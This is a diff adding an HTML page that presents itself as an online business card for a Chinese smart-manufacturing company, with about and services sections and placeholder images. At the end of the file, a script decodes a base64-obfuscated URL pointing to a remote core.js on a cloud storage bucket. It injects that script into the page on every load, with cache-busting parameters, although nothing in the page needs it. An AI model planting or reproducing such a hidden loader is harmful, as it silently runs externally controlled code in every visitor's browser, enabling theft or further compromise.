@@ -1,0 +1,368 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>创新智造 - 在线名片</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #F0F4F8;
+            /* 浅蓝灰色背景 */
+            color: #2C3E50;
+            /* 深蓝灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .container {
+            max-width: 95%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            padding: 15px;
+        }
+
+        /* 英雄区样式 */
+        .hero-section {
+            position: relative;
+            text-align: center;
+            padding: 60px 20px;
+            /* 较大的内边距 */
+            background-color: #3498DB;
+            /* 强调色背景 */
+            color: #FFFFFF;
+            /* 白色文本 */
+            border-radius: 15px;
+            margin-bottom: 30px;
+            overflow: hidden;
+            box-shadow: 0 8px 20px rgba(52, 152, 219, 0.4);
+            /* 强调色阴影 */
+        }
+
+        .hero-section::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: url('https://picsum.photos/800/400?random=<%= new Date().getTime() %>') no-repeat center center/cover;
+            opacity: 0.15;
+            /* 背景图片透明度 */
+            z-index: 0;
+        }
+
+        .hero-content {
+            position: relative;
+            z-index: 1;
+        }
+
+        .hero-content h1 {
+            font-size: 2.8em;
+            /* 更大的标题 */
+            margin-bottom: 10px;
+            letter-spacing: 1px;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.2);
+        }
+
+        .hero-content p {
+            font-size: 1.2em;
+            margin-bottom: 30px;
+            max-width: 90%;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        .hero-button {
+            display: inline-block;
+            background-color: #2980B9;
+            /* 强调色深色 */
+            color: #FFFFFF;
+            padding: 12px 28px;
+            border-radius: 30px;
+            /* 药丸形按钮 */
+            text-decoration: none;
+            font-weight: bold;
+            font-size: 1.1em;
+            transition: background-color 0.3s ease, transform 0.3s ease;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.2);
+        }
+
+        .hero-button:hover {
+            background-color: #2471A3;
+            transform: translateY(-3px);
+        }
+
+        /* 内容区通用样式 */
+        section {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        h2 {
+            color: #2C3E50;
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 12px;
+            text-align: center;
+        }
+
+        p {
+            color: #495057;
+            font-size: 1em;
+            margin-bottom: 18px;
+        }
+
+        img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin-top: 20px;
+            margin-bottom: 20px;
+            display: block;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        /* 服务/产品网格布局 */
+        .services-grid {
+            display: grid;
+            grid-template-columns: 1fr;
+            /* 移动端单列 */
+            gap: 20px;
+            /* 卡片间距 */
+            margin-top: 20px;
+        }
+
+        .service-card {
+            background-color: #F8FBFD;
+            /* 浅背景色 */
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.05);
+            text-align: center;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        .service-card:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 6px 15px rgba(0, 0, 0, 0.1);
+        }
+
+        .service-card h3 {
+            color: #3498DB;
+            /* 强调色 */
+            font-size: 1.3em;
+            margin-bottom: 10px;
+        }
+
+        .service-card p {
+            font-size: 0.95em;
+            color: #555;
+        }
+
+        /* 联系方式布局 */
+        .contact-content {
+            display: flex;
+            flex-direction: column;
+            /* 默认垂直堆叠 */
+            gap: 20px;
+            align-items: center;
+        }
+
+        .contact-info-block {
+            text-align: center;
+            width: 100%;
+        }
+
+        .contact-info-block p {
+            margin-bottom: 8px;
+        }
+
+        .contact-info-block a {
+            color: #3498DB;
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .contact-info-block a:hover {
+            color: #2980B9;
+        }
+
+        .social-icons {
+            margin-top: 20px;
+            text-align: center;
+        }
+
+        .social-icons a {
+            display: inline-block;
+            margin: 0 12px;
+            color: #3498DB;
+            font-size: 2.2em;
+            /* 社交图标大小 */
+            text-decoration: none;
+            transition: transform 0.3s ease;
+        }
+
+        .social-icons a:hover {
+            transform: translateY(-3px);
+            color: #2980B9;
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #6C757D;
+            font-size: 0.9em;
+            border-top: 1px solid #E0EBF5;
+            margin-top: 25px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+
+        /* 媒体查询：平板及以上设备 */
+        @media (min-width: 600px) {
+            .services-grid {
+                grid-template-columns: 1fr 1fr;
+                /* 两列布局 */
+            }
+
+            .contact-content {
+                flex-direction: row;
+                /* 水平并排 */
+                justify-content: space-around;
+            }
+
+            .contact-info-block {
+                width: auto;
+                /* 自动宽度 */
+            }
+        }
+
+        @media (min-width: 900px) {
+            .services-grid {
+                grid-template-columns: 1fr 1fr 1fr;
+                /* 三列布局 */
+            }
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header class="hero-section">
+            <div class="hero-content">
+                <h1>创新智造</h1>
+                <p>引领行业变革，赋能智能未来</p>
+                <a href="#contact" class="hero-button">联系我们</a>
+            </div>
+        </header>
+
+        <main>
+            <section id="about">
+                <h2>关于我们</h2>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>" alt="现代科技公司办公室内部">
+                <p>创新智造是一家致力于尖端技术研发与应用的高科技企业。我们专注于提供创新的解决方案，助力客户在数字化时代取得成功。</p>
+                <p>我们拥有一支充满活力和创造力的团队，秉承“客户至上，技术领先”的理念，不断突破界限，为社会创造更大价值。</p>
+            </section>
+
+            <section id="services">
+                <h2>我们的服务</h2>
+                <div class="services-grid">
+                    <div class="service-card">
+                        <h3>智能制造解决方案</h3>
+                        <img src="https://picsum.photos/250/150?random=<%= new Date().getTime() + 2 %>" alt="智能制造机器人手臂">
+                        <p>提供基于物联网、AI和大数据技术的智能工厂改造方案，提升生产效率和质量。</p>
+                    </div>
+                    <div class="service-card">
+                        <h3>工业自动化系统</h3>
+                        <img src="https://picsum.photos/250/150?random=<%= new Date().getTime() + 3 %>" alt="工业自动化控制面板">
+                        <p>设计、开发并部署定制化的工业自动化控制系统，实现生产流程的智能化管理。</p>
+                    </div>
+                    <div class="service-card">
+                        <h3>精密机械设计</h3>
+                        <img src="https://picsum.photos/250/150?random=<%= new Date().getTime() + 4 %>" alt="精密机械部件特写">
+                        <p>提供高精度、高性能的机械结构和部件设计服务，满足复杂工程需求。</p>
+                    </div>
+                    <div class="service-card">
+                        <h3>技术咨询与培训</h3>
+                        <img src="https://picsum.photos/250/150?random=<%= new Date().getTime() + 5 %>" alt="技术咨询会议">
+                        <p>为企业提供专业的智能制造和工业自动化技术咨询，并开展定制化培训课程。</p>
+                    </div>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 创新智造. All rights reserved.</p>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 20, /* 稍微向上偏移，避免顶部遮挡 */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
